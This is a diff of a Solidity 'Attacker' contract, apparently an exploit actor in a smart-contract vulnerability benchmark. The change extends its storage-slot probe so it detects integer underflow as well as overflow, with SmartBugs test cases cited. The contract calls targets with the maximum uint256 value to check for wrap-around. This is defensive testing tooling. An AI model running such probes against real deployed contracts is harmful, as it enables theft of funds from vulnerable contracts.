@@ -1391,30 +1391,43 @@ contract Attacker {
     /// ignores its argument satisfies it -- and a fixed magic value would miss any
     /// contract whose accumulator starts non-zero. Observing the wrap directly needs no
     /// per-contract knowledge and no source analysis.
-    function attack(address t, uint256[] memory) external payable returns (bool) {
-        uint256 slot = _probe(t);
-        if (slot == type(uint256).max) return false;      // nothing accumulates
+    uint256 internal accSlot;
+    bool internal accUp;          // the calibration moved the word upward
 
-        uint256 before = uint256(vm_load(t, slot));
+    function attack(address t, uint256[] memory) external payable returns (bool) {
+        if (!_probe(t)) return false;                     // nothing accumulates
+
+        uint256 before = uint256(vm_load(t, accSlot));
         (bool ok, ) = t.call(abi.encodeWithSignature(__ACC_SIG__, type(uint256).max));
         if (!ok) return false;                            // the guard fired
-        uint256 after_ = uint256(vm_load(t, slot));
+        uint256 after_ = uint256(vm_load(t, accSlot));
 
-        // Adding the largest representable value can only decrease the accumulator by
-        // wrapping. A checked implementation never reaches here.
-        return after_ < before;
+        // The largest representable value can only move the word the *wrong* way, and
+        // which way is wrong depends on the operation the calibration observed. A
+        // checked implementation never reaches here either way.
+        return accUp ? after_ < before : after_ > before;
     }
 
-    /// Which slot the entrypoint accumulates into, or max if none does.
-    function _probe(address t) internal returns (uint256) {
+    /// Which slot the entrypoint accumulates into, and in which direction.
+    ///
+    /// Looking only for a slot that *increased* halves the vulnerability class:
+    /// `count -= input` decreases it, so the probe reported "nothing accumulates" and
+    /// every underflow in SmartBugs -- `integer_overflow_minimal` is
+    /// `uint count = 1; count -= input;` -- was called un-exploitable. Underflow is not
+    /// a different bug from overflow, it is the same missing check on the other operator.
+    function _probe(address t) internal returns (bool) {
         uint256[8] memory pre;
         for (uint256 i = 0; i < 8; ++i) pre[i] = uint256(vm_load(t, i));
         (bool ok, ) = t.call(abi.encodeWithSignature(__ACC_SIG__, uint256(1)));
-        if (!ok) return type(uint256).max;
+        if (!ok) return false;
         for (uint256 i = 0; i < 8; ++i) {
-            if (uint256(vm_load(t, i)) > pre[i]) return i;
+            uint256 now_ = uint256(vm_load(t, i));
+            if (now_ == pre[i]) continue;
+            accSlot = i;
+            accUp = now_ > pre[i];
+            return true;
         }
-        return type(uint256).max;
+        return false;
     }
 
     /// `vm.load` without importing forge-std, so the actor stays version-agnostic.
